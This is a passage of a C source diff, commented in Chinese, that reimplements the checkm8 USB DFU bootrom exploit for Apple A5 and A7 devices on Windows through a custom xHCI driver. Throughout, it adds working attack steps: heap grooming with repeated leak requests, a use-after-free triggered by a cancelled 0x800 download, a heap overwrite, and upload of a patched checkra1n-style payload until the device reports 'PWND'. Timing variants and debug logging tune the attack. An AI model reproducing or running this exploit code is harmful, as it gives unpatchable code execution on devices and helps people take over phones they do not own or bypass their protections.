+    printf("初始 GETSTATE cc=%lu state=%u\n", cc, buf[0]);
+
+    for (i = 0; i < 3; i++) {
+        memset(buf, 0xAA, 0x40);
+        do_ctrl_out(0x21, 1, 0, 0, 0x40, buf, &cc);           /* DNLOAD 64B */
+        printf("[%d] DNLOAD(64)  cc=%lu ", i, cc);
+        memset(buf, 0, sizeof(buf));
+        do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+        printf("GETSTATUS cc=%lu state=%u\n", cc, buf[4]);
+
+        do_ctrl_out(0x21, 6, 0, 0, 0, NULL, &cc);              /* ABORT */
+        printf("[%d] ABORT       cc=%lu ", i, cc);
+        memset(buf, 0, sizeof(buf));
+        do_ctrl(0xA1, 5, 0, 0, 1, buf, &cc);
+        printf("GETSTATE cc=%lu state=%u\n", cc, buf[0]);
+        if (cc == 4) {
+            /* EP0 被 halt：试试总线复位能不能救回来，以及状态是否保留 */
+            int st2 = a5_reset((int)port);
+            printf("      after reset stage=%d ", st2);
+            memset(buf, 0, sizeof(buf));
+            do_ctrl(0xA1, 5, 0, 0, 1, buf, &cc);
+            printf("GETSTATE cc=%lu state=%u\n", cc, buf[0]);
+            memset(buf, 0, sizeof(buf));
+            do_ctrl(0x80, 6, 0x0100, 0, 18, buf, &cc);
+            printf("      GET_DESC cc=%lu idV=%02X%02X idP=%02X%02X\n",
+                   cc, buf[9], buf[8], buf[11], buf[10]);
+            break;
+        }
+    }
+
+    /* 零长度 DNLOAD：正常实现应进入 dnload-sync(6) */
+    do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
+    printf("DNLOAD(0)     cc=%lu ", cc);
+    memset(buf, 0, sizeof(buf));
+    do_ctrl(0xA1, 5, 0, 0, 1, buf, &cc);
+    printf("GETSTATE cc=%lu state=%u\n", cc, buf[0]);
+
+    /* 收尾 */
+    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+    printf("CLRSTATUS     cc=%lu\n", cc);
+    return 0;
+}
+
+
 static int a5_reset(int port)
 {
     ULONG die[2];
@@ -363,6 +1010,7 @@ static int a5_probe_serial(char *out, int max)
 static int do_ctrl_out(int rt, int req, int val, int idx, int len, const unsigned char *data,
                        unsigned long *pcc)
 {
+    long long _t0 = now_us();
     static unsigned char inbuf[8192];
     static unsigned char outbuf[128];
     CTRL_REQ q;
@@ -375,6 +1023,7 @@ static int do_ctrl_out(int rt, int req, int val, int idx, int len, const unsigne
     DWORD g = 0;
     int r = ioctl(IMAG_XHCI_CTRL, inbuf, sizeof(q) + len, outbuf, sizeof(outbuf), &g);
     if (pcc) *pcc = ((CTRL_REQ *)outbuf)->outcc;
+    tlog_row(rt, req, val, idx, len, len, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
 }
 
@@ -420,6 +1069,7 @@ static int do_ctrl_out_ex(int rt, int req, int val, int idx, int wlen,
                           const unsigned char *data, int dlen, int timeout,
                           unsigned long *pcc)
 {
+    long long _t0 = now_us();
     static unsigned char inbuf[8192];
     static unsigned char outbuf[128];
     CTRL_REQ q;
@@ -436,6 +1086,7 @@ static int do_ctrl_out_ex(int rt, int req, int val, int idx, int wlen,
     if (dlen && data) memcpy(inbuf + sizeof(q), data, dlen);
     r = ioctl(IMAG_XHCI_CTRL, inbuf, sizeof(q) + dlen, outbuf, sizeof(outbuf), &g);
     if (pcc) *pcc = ((CTRL_REQ *)outbuf)->outcc;
+    tlog_row(rt, req, val, idx, wlen, dlen, (pcc ? *pcc : 0), now_us() - _t0);
     return r;
 }
 
@@ -485,6 +1136,15 @@ static int g_setup(void) {
     }
     printf("   SETUP failed\n");
     return 1;
+}
+
+static void a7_beep(int times)
+{
+    int i;
+    for (i = 0; i < times; i++) {
+        Beep(1400, 140);
+        Sleep(90);
+    }
 }
 
 static int g_spray(int n, int doclr) {
@@ -560,7 +1220,7 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
     ZeroMemory(data, sizeof(data));
 
     die[0] = port; die[1] = 0x103;
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(200);
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
@@ -583,7 +1243,7 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
             Sleep(250);
             for (k = 0; k < 4; k++) { st0 = a7_dfu_state(); if (st0 == 8) break; Sleep(120); }
             printf("  收尾到状态=%d，端口复位\n", st0);
-            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
             Sleep(400);
             st0 = a7_dfu_state();
             printf("  复位后状态=%d\n", st0);
@@ -678,11 +1338,19 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
        它那句 CLR_STATUS 是"发了不看结果"，而我们的驱动在超时后会去恢复端点，
        反而把 EP0 弄坏 —— 所以这里干脆不发。 */
 
+    /* gaster 的 CLR_STATUS 是"发了不等"（抓包里 status=-115 EINPROGRESS）。
+       同步发会走进驱动的超时恢复路径、把 EP0 弄坏；这里改成异步，发出即继续。 */
+    if (!getenv("A7_NO_CLRSTATUS")) {
+        unsigned long s2 = 0;
+        async_ctrl(0x21, 4, 0, 0, 0, NULL, 30, &s2);
+        printf("  clr_status(异步,不等结果) sent=%lu\n", s2);
+    }
+
     /* 但我们的实测是：喷完之后 EP0 被 HALT，什么都发不进去。
        端口复位能救活 EP0，而且不丢 DFU 状态和 SRAM —— 那就先复位再做 overwrite。 */
     if (getenv("A7_RESET_AFTER_SPRAY")) {
         printf("  喷后端口复位救 EP0 ...\n");
-        ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
         Sleep(400);
         printf("  复位后状态=%d\n", a7_dfu_state());
     }
@@ -737,6 +1405,8 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
         if (getenv("A7_SKIP_OW")) {
             /* 对照实验：跳过 overwrite，看喷完之后设备还能不能正常收 DNLOAD */
             printf("  [对照] 跳过 overwrite\n");
+        } else if (getenv("A7_SKIP_OW2")) {
+            printf("  [跳过 overwrite] gaster 流程里没有带数据的 02/03\n");
         } else if (getenv("A7_ASYNC_OW")) {
             /* 只发 SETUP+DATA、不收状态阶段：设备不会 STALL，也就不会把 EP0 关死 */
             g_asyncDataLen = 0x30;
@@ -758,8 +1428,10 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
             return 5;
         }
 
-        /* 分诊：overwrite 之后到底是"设备不理人"还是"我们主机端点坏了" */
-        if (!getenv("A7_SKIP_OW")) {
+        /* 分诊：overwrite 之后到底是"设备不理人"还是"我们主机端点坏了"。
+           注意：这段里的 ClearFeature 会把主机 EP0 的 TD 挂死，进而毁掉整轮，
+           参考实现没有这一步。默认关闭，只在 A7_DIAG=1 时用于调试。 */
+        if (!getenv("A7_SKIP_OW") && getenv("A7_DIAG")) {
             unsigned long d2[2] = {0, 0};
             unsigned long cf1 = 0, cf2 = 0;
             ioctl(IMAG_XHCI_NOOP, NULL, 0, d2, sizeof(d2), NULL);
@@ -793,7 +1465,7 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
                 /* 只有彻底没救时才复位（会冲掉漏洞效果） */
                 if (pc3 != 1 && cc == 6) {
                     printf("  端口复位救 EP0（会丢失效果，仅用于继续调试）...\n");
-                    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+                    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
                     Sleep(400);
                     printf("  复位后状态=%d\n", a7_dfu_state());
                 }
@@ -817,18 +1489,24 @@ static int a7_pwn(unsigned long port, int leakOverride, int sprayDelayUs)
         for (i = 0; i < off; i += 0x800) {
             int n = off - i;
             if (n > 0x800) n = 0x800;
+            /* 参考抓包：wValue/wIndex 都是 0，中间不插 GETSTATUS */
             do_ctrl_out(0x21, 1, 0, 0, n, data + i, &cc);
             printf("  dnload %d/%d cc=%lu\n", i + n, off, cc);
             if (cc != 1) return 6;
         }
-        do_ctrl_out(0x21, 1, 0, 0, 16, zeros, &cc);   /* 16 字节后缀 */
-        do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);     /* 零长度 */
+        do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);     /* 零长度收尾 */
         printf("  manifest 状态: %d %d %d\n", a7_dfu_state(), a7_dfu_state(), a7_dfu_state());
     }
 
     /* ---------------- 验收 ---------------- */
+    /* gaster 在这一步提示"拔插两次"：设备要靠重新枚举才会以 pwned 身份回来。
+       用主板蜂鸣器提醒，然后等用户操作。 */
+    a7_beep(2);
+    printf("  >>> 请现在拔插设备两次（听到蜂鸣）\n");
+    Sleep(9000);
+    a7_beep(1);
     Sleep(300);
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(300);
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
@@ -865,7 +1543,7 @@ static int a7c_pwn(unsigned long port, int leak, int truncUs)
     ZeroMemory(data, sizeof(data));
     die[0] = port; die[1] = 0x103;
 
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(250);
     read_serial(ser, sizeof(ser));
     printf("  dev: %s\n", ser);
@@ -888,7 +1566,7 @@ static int a7c_pwn(unsigned long port, int leak, int truncUs)
 
     /* ---- 4. 复位 + 重连 ---- */
     printf("[3/6] 复位重连\n");
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
 
     /* ---- 5. 02/03 只发一次 ---- */
@@ -972,7 +1650,7 @@ static int a7c_pwn(unsigned long port, int leak, int truncUs)
     }
 
     Sleep(150);
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
@@ -993,8 +1671,16 @@ static int a7c_pwn(unsigned long port, int leak, int truncUs)
 #define A7_OW_OFF      0x580
 #define A7_OW_LEN      0x30
 
+static int a7x_pwn2(unsigned long port, int truncUs, int leakN);
+
 static int a7x_pwn(unsigned long port)
 {
+    return a7x_pwn2(port, 100, A7_LEAK_N);
+}
+
+static int a7x_pwn2(unsigned long port, int truncUs, int leakN)
+{
+    int leakDelayUs = 0;
     unsigned long die[2], cc = 0, sent = 0;
     static unsigned char zeros[0x800];
     static unsigned char owbuf[A7_OW_OFF + A7_OW_LEN + 0x10];
@@ -1009,7 +1695,7 @@ static int a7x_pwn(unsigned long port)
     ZeroMemory(data, sizeof(data));
     die[0] = port; die[1] = 0x103;
 
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(300);
     /* 上一轮失败会停在 5（DNLOAD-IDLE）：零长度收尾 → 复位，回到干净的 2 */
     {
@@ -1018,7 +1704,7 @@ static int a7x_pwn(unsigned long port)
             do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);
             Sleep(200);
             for (k = 0; k < 5; k++) { st = a7_dfu_state(); if (st == 8) break; Sleep(100); }
-            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
             Sleep(350);
         }
     }
@@ -1027,70 +1713,163 @@ static int a7x_pwn(unsigned long port)
     if (!strstr(ser, "CPID:8960")) { printf("  不是 A7\n"); return 1; }
     if (strstr(ser, "PWND:["))     { printf("  已经 pwned\n"); return 0; }
 
+    tlog_open();
+    tlog_mark("start");
+
+    /* A5X_BARE=1：裸模式（BSR=1），设备不出地址，和 Arduino 的 addr=0 一致。
+       这种模式插槽停在 Default，STALL 之后只能用 rebuild 救，不能用 Reset EP。 */
+    if (getenv("A5X_BARE")) {
+        unsigned long v = 1;
+        int r = ioctl(IMAG_XHCI_SETBSR, &v, sizeof(v), NULL, 0, NULL);
+        printf("  BSR=1（裸模式）rc=%d\n", r);
+    }
+
+    /* 预检：干净设备进 DFU 后一定停在 2(idle)。不是 2 就别跑了 ——
+       上一次失败会把状态机留在 5/7/8 甚至读不出来，跑出来的数据全是废的。 */
+    {
+        int st0 = a7_dfu_state();
+        printf("  起始状态=%d %s\n", st0, st0 == 2 ? "(干净)" : "(不干净！)");
+        if (st0 != 2) {
+            printf("  ✗ 设备状态不干净，请重新进 DFU 再跑（本轮直接退出，不消耗设备）\n");
+            return 5;
+        }
+    }
+
+    /* 自愈：上一次失败会把设备停在 5(DNLOAD-IDLE) 或 7(MANIFEST)，
+       这时能读到串号，但 DFU 状态机是脏的 —— 必须先弄回 2(idle) 再开工。 */
+    {
+        int st = a7_dfu_state(), k;
+        if (st == 5 || st == 7) {
+            do_ctrl_out(0x21, 1, 0, 0, 0, NULL, &cc);      /* 零长度收尾 */
+            Sleep(200);
+            for (k = 0; k < 6; k++) { st = a7_dfu_state(); if (st == 8 || st == 2) break; Sleep(100); }
+            ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+            Sleep(400);
+            printf("  自愈后状态=%d\n", a7_dfu_state());
+        }
+    }
+
     /* ================= 阶段 A：堆塑形 ================= */
+    tlog_mark("A1");
     printf("[A1] 复位完成，发 02/03\n");
     if (!getenv("A7X_NOSTALL")) do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
     printf("     cc=%lu，立刻复位（模拟 macOS 的 ClearPipeStall）\n", cc);
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
     printf("     复位后状态=%d，再等 500ms\n", a7_dfu_state());
     Sleep(500);
 
-    printf("[A2] leak × %d\n", A7_LEAK_N);
+    tlog_mark("A2");
+    {
+        const char *e = getenv("A7X_LEAK_US");
+        leakDelayUs = e ? atoi(e) : 0;
+        printf("[A2] leak × %d（间隔 %dµs）\n", leakN, leakDelayUs);
+    }
     ok = 0;
-    for (i = 0; i < A7_LEAK_N; i++) {
+    for (i = 0; i < leakN; i++) {
         cc = 0;
         ZeroMemory(lb, sizeof(lb));
         do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, lb, &cc);
         if (i == 0) printf("     第1次 cc=%lu 数据=%02X %02X %02X %02X\n", cc, lb[0], lb[1], lb[2], lb[3]);
         if (cc == 1) ok++;
+        {
+            const char *e = getenv("A7X_LEAK_US");
+            int us = e ? atoi(e) : 0;
+            if (us > 0) { udelay(us); leakDelayUs = us; }
+        }
         if ((i % 2000) == 1999) printf("     %d 次\n", i + 1);
         if (cc != 1 && i > 5) { printf("     第 %d 次失败(cc=%lu)，停\n", i, cc); break; }
     }
-    printf("     成功 %d/%d\n", ok, A7_LEAK_N);
-    if (ok < A7_LEAK_N) return 4;
+    printf("     成功 %d/%d\n", ok, leakN);
+    if (ok < leakN) return 4;
 
+    tlog_mark("A3");
     printf("[A3] no_leak(0x41)\n");
     ZeroMemory(lb, sizeof(lb));
     do_ctrl(0x80, 6, 0x0304, 0x040A, 0x41, lb, &cc);
     printf("     cc=%lu\n", cc);
 
     /* ================= 阶段 B：利用 ================= */
+    tlog_mark("B1");
     printf("[B1] 复位重连\n");
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
 
-    printf("[B2] UaF 触发（0x800, 100µs）\n");
+    tlog_mark("B2");
+    printf("[B2] UaF 触发（0x800, %dµs）\n", truncUs);
     g_asyncDataLen = 0x800;
-    cc = async_ctrl(0x21, 1, 0, 0, 0x800, zeros, 100, &sent);
+    cc = async_ctrl(0x21, 1, 0, 0, 0x800, zeros, truncUs, &sent);
     g_asyncDataLen = 0;
     printf("     cc=%lu sent=0x%lX\n", cc, sent);
 
-    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
-    printf("[B3] CLR_STATUS cc=%lu\n", cc);
-    Sleep(500);
+    if (getenv("A7X_CLR2")) {
+        /* 变体：先复位把 EP0 救活，再发 CLR_STATUS —— 否则它 31ms 超时，从没真正生效过 */
+        tlog_mark("B4");
+        printf("[B4] 先复位\n");
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(400);
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        tlog_mark("B3");
+        printf("[B3] CLR_STATUS(复位后) cc=%lu\n", cc);
+        Sleep(500);
+    } else {
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        tlog_mark("B3");
+        printf("[B3] CLR_STATUS cc=%lu\n", cc);
+        Sleep(500);
 
-    printf("[B4] 复位重连\n");
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
-    Sleep(400);
+        tlog_mark("B4");
+        printf("[B4] 复位重连\n");
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(400);
+    }
 
     if (!getenv("A7X_NOSTALL")) do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+    tlog_mark("B5");
     printf("[B5] 02/03 cc=%lu，立刻复位\n", cc);
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
     printf("     复位后状态=%d\n", a7_dfu_state());
 
     ZeroMemory(lb, sizeof(lb));
     do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, lb, &cc);
+    tlog_mark("B6");
     printf("[B6] leak×1 cc=%lu\n", cc);
 
     /* ---------- overwrite：0x5B0 总长，blob 放在 0x580 ---------- */
     a7_put64(owbuf + A7_OW_OFF + 0x20, 0x180380000ULL);
+    tlog_mark("B7");
     printf("[B7] overwrite %d 字节（blob@0x%X）\n", A7_OW_OFF + A7_OW_LEN, A7_OW_OFF);
     cc = 0;
     do_ctrl_out(0x00, 0x00, 0, 0, A7_OW_OFF + A7_OW_LEN, owbuf, &cc);
     printf("     cc=%lu\n", cc);
     printf("     之后状态=%d\n", a7_dfu_state());
+
+    /* ---------- 验证：overwrite 到底有没有落进设备堆 ----------
+       泄漏请求会把设备侧缓冲区的内容回读给我们。如果那 0x30 字节真的写进了堆，
+       后面某次分配复用同一块内存时，泄漏里就会出现 0x180380000 这个魔数。 */
+    if (getenv("A7X_SCAN")) {
+        static const unsigned char magic[8] = {0x00,0x00,0x80,0x38,0x01,0x00,0x00,0x00};
+        int n, k, hit = 0;
+        printf("[SCAN] overwrite 后扫 200 次泄漏里的魔数\n");
+        for (n = 0; n < 200; n++) {
+            ZeroMemory(lb, sizeof(lb));
+            cc = 0;
+            do_ctrl(0x80, 6, 0x0304, 0x040A, 0x40, lb, &cc);
+            if (cc != 1) continue;
+            for (k = 0; k + 8 <= 0x40; k++) {
+                if (memcmp(lb + k, magic, 8) == 0) {
+                    printf("  第 %d 次泄漏，偏移 0x%X 命中魔数！前16字节:", n, k);
+                    for (k = 0; k < 16; k++) printf(" %02X", lb[k]);
+                    printf("\n");
+                    hit = 1;
+                    break;
+                }
+            }
+            if (hit) break;
+        }
+        if (!hit) printf("  200 次都没读到魔数（写入可能落在别的对象上）\n");
+    }
 
     /* ---------- payload（checkra1n 版，928 字节，带 14 处地址补丁和两段跳板）---------- */
     memcpy(data, g_a7c_payload, sizeof(g_a7c_payload));
@@ -1098,10 +1877,11 @@ static int a7x_pwn(unsigned long port)
 
     cc = 0;
     do_ctrl_out(0x21, 1, 0, 0, off, data, &cc);
+    tlog_mark("B8");
     printf("[B8] payload %d 字节 cc=%lu\n", off, cc);
 
     Sleep(150);
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(500);
     ZeroMemory(ser, sizeof(ser));
     read_serial(ser, sizeof(ser));
@@ -1131,7 +1911,7 @@ static int a7x2_pwn(unsigned long port)
     ZeroMemory(data, sizeof(data));
     die[0] = port; die[1] = 0x103;
 
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(300);
     read_serial(ser, sizeof(ser));
     printf("  dev: %s\n", ser);
@@ -1163,7 +1943,7 @@ static int a7x2_pwn(unsigned long port)
 
     /* ---------- 复位（参考实现有这一步）---------- */
     printf("[B] 复位 → UaF\n");
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
     Sleep(400);
 
     g_asyncDataLen = 0x800;
@@ -1171,13 +1951,22 @@ static int a7x2_pwn(unsigned long port)
     g_asyncDataLen = 0;
     printf("    UaF cc=%lu sent=0x%lX\n", cc, sent);
 
-    do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
-    printf("    CLR_STATUS cc=%lu\n", cc);
-    Sleep(500);
+    if (getenv("A7X_CLR2")) {
+        /* 变体：先复位把 EP0 救活，再发 CLR_STATUS（否则它 31ms 超时，从没生效过） */
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(400);
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        printf("    CLR_STATUS(复位后) cc=%lu\n", cc);
+        Sleep(500);
+    } else {
+        do_ctrl_out(0x21, 4, 0, 0, 0, NULL, &cc);
+        printf("    CLR_STATUS cc=%lu\n", cc);
+        Sleep(500);
 
-    /* ---------- 又一次复位（参考实现有）---------- */
-    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
-    Sleep(400);
+        /* ---------- 又一次复位（参考实现有）---------- */
+        tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+        Sleep(400);
+    }
 
     /* ---------- 收尾：02/03 → 1 次 leak → overwrite → payload ---------- */
     printf("[C] 02/03 → leak×1 → overwrite → payload\n");
@@ -1201,6 +1990,673 @@ static int a7x2_pwn(unsigned long port)
 
     /* ---------- 收尾 ---------- */
     Sleep(150);
+    tlog_mark("reset"); ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(500);
+    ZeroMemory(ser, sizeof(ser));
+    read_serial(ser, sizeof(ser));
+    printf("  之后串号: %s\n", ser[0] ? ser : "(读不到)");
+    if (strstr(ser, "PWND:[")) { printf("  >>> OK: pwned <<<\n"); return 0; }
+    return 7;
+}
+
+/* ================= A5：checkm8-a5 一比一复刻 =================
+   依据：docs/PwnA5/ref/checkm8-a5/checkm8-a5.ino + 实机 trace
+   三个阶段（与源码逐行对应）：
+
+   阶段1 heap_feng_shui
+       02/03(wIndex=0x80) 一次 → 620 次 GET_DESCRIPTOR(0x80) → no_leak(0x81)
+   阶段2 set_global_state
+       21/01 wLen=0x40 发 2 包 → ZLP → GET_STATUS ×2 → 21/01 wLen=0x700 发 28 包
+   阶段3 heap_occupation
+       no_leak(0x81) → 00/00 wLen=0x40（0xCC 垫包 + overwrite）→
+       21/01 wLen=640（0xCC 垫包 + 640 字节 payload）
+
+   注意：参考实现里**没有**"0x800 传一半掐断"这一步。 */
+
+/* ============ A5：ipwndfu 原生流程（嫁接版） ============
+   为什么另起一条：
+     checkm8-a5（Arduino）那套要求"发满数据但不发 status 阶段"，
+     xHCI 的 TD 必须完整（SETUP+DATA+STATUS），做不到。
+     而 ipwndfu 的流程用"提交后立刻取消"（async + 短窗口），正是 xHCI 能表达的。
+
+   分工：
+     结构借 ipwndfu —— 阶段之间 USB reset、0x800 用 100µs 取消、DFU_CLRSTATUS、最后 reset 触发
+     参数用 checkm8-a5（A5 上真正验证过）—— 620 次 leak / wLength 0x80 / padding 0x640 / 64B overwrite
+
+   注：ipwndfu 的 A5 配置历史上没成功过，但它的 overwrite 是借 8947 的 0x660（注释写 unknown），
+       跟 A5 实际的 128 字节堆块不匹配。这里换成 checkm8-a5 的 64 字节版本。 */
+static int a5x_ipwndfu(unsigned long port)
+{
+    unsigned long die[2], cc = 0, sent = 0;
+    unsigned char buf[0x100];
+    static unsigned char data[0x800];
+    char ser[256];
+    int i;
+    const unsigned char *payload = g_a5_payload_8942;
+    int padding = g_a5_padding_8942;
+    unsigned long leaks = getenv("A5X_LEAKS") ? strtoul(getenv("A5X_LEAKS"), NULL, 10) : 620;
+    unsigned long leakwin = getenv("A5X_LEAK_WIN") ? strtoul(getenv("A5X_LEAK_WIN"), NULL, 10) : 12000;
+
+    memset(data, 0, sizeof(data));
+    die[0] = port; die[1] = 0x103;
+
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    read_serial(ser, sizeof(ser));
+    printf("  dev: %s\n", ser[0] ? ser : "(读不到)");
+    if (!strstr(ser, "CPID:8942")) { printf("  不是 8942，停手\n"); return 1; }
+    if (strstr(ser, "PWND:["))     { printf("  已经 pwned\n"); return 0; }
+    printf("  padding=0x%X  leaks=%lu  窗口=%luµs\n", padding, leaks, leakwin);
+
+    /* ---- 阶段 1：堆风水 ---- */
+    printf("[1/4] stall + %lu 次 leak + no_leak\n", leaks);
+    do_ctrl_out(0x02, 3, 0, 0x80, 0, NULL, &cc);
+    printf("  stall cc=%lu\n", cc);
+
+    /* stall 之后必须端口复位，把设备拉回干净状态再泄漏 ——
+       这是 A5X_RESET_AFTER_STALL 的行为，漏掉它 no_leak 就会 0xFFFF0020。 */
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(300);
+    printf("  复位后状态=%d\n", a7_dfu_state());
+
+    for (i = 0; i < (int)leaks; i++) {
+        sent = 0;
+        /* 泄漏必须用"SETUP 后等 12ms 再推 IN"这个原语（g_asyncSetupDelay），
+           跟朋友 trace 里 12ms 的包间距对应；直接把 SETUP+DATA 一起发、
+           12ms 后再 Stop，是另一种语义，实测会让 no_leak 收尾失败。 */
+        g_asyncSetupDelay = leakwin;
+        async_ctrl(0x80, 6, 0x0304, 0x040A, 0x80, NULL, 1500, &sent);
+        g_asyncSetupDelay = 0;
+        if ((i % 200) == 199) printf("  %d/%lu\n", i + 1, leaks);
+    }
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0x80, 6, 0x0304, 0x040A, 0x81, buf, &cc);
+    printf("  no_leak cc=%lu\n", cc);
+
+    /* ---- USB reset（ipwndfu 在每个阶段之间都做）---- */
+    printf("  USB reset\n");
+    ioctl(IMAG_XHCI_PORT, die, sizeof(die), NULL, 0, NULL);
+    Sleep(500);
+    read_serial(ser, sizeof(ser));
+    printf("  reset 后: %s\n", ser[0] ? ser : "(读不到)");
+    /* reset 之后先用一笔小传输探一下 EP0 环：能通说明环正常，
+       后面 0x800 若还 cc=27，那就是长度/结构问题而不是环问题。 */
+    ZeroMemory(buf, sizeof(buf));
+    do_ctrl(0xA1, 3, 0, 0, 6, buf, &cc);
+    printf("  探测 GET_STATUS cc=%lu 状态=%u\n", cc, buf[4]);
+
+    /* 长度阶梯：async 路径在不同长度下的表现。
+       小包（6B）走同步路径一直是通的，大包（1664B）走异步一直 cc=27。
+       这里用同一套 async 原语扫长度，找出"从多大开始失败"——
+       若 8/64 也失败，是 EP0 配置（MPS）问题；
+       若小长度通过、大长度失败，是 TD 长度/缓冲问题。 */
+    if (getenv("A5X_PROBE_LEN")) {
+        static const int lens[] = { 8, 16, 32, 64, 128, 256, 512 };
+        int li;
+        for (li = 0; li < (int)(sizeof(lens) / sizeof(lens[0])); li++) {
+            unsigned long s9 = 0;
+            cc = async_ctrl(0x80, 6, 0x0304, 0x040A, (USHORT)lens[li], NULL, 2000, &s9);
+            printf("      [probe] GET_DESC wLen=%d cc=%lu sent=0x%lX\n", lens[li], cc, s9);
+        }
+    }
+
+    /* 预热：端口复位后第一条 async 传输必然 cc=27 —— 环刚被重建，
+       控制器还没把出队指针走起来。用一条无关紧要的 GET_DESC 把它吃掉，
+       否则第一条真正要发的大包会被这条规律误伤（run-24~32 全部栽在这）。 */
+    {
+        unsigned long sw = 0;
+        async_ctrl(0x80, 6, 0x0304, 0x040A, 16, NULL, 2000, &sw);
+    }
+
+    /* ---- 阶段 2：0x800 发一点就取消 + CLRSTATUS ---- */
+    printf("[2/4] setup: 0x800 短窗口取消 + DFU_CLRSTATUS\n");
+    memset(data, 'A', sizeof(data));
+    {
+        /* 长度：ipwndfu 原版用 0x800（2048），但 A5 上实测 cc=27/sent=0 发不出去；
+           run-18 里 0x680(1664) 是能发的，所以这里用 A5 自己的 padding+0x40。 */
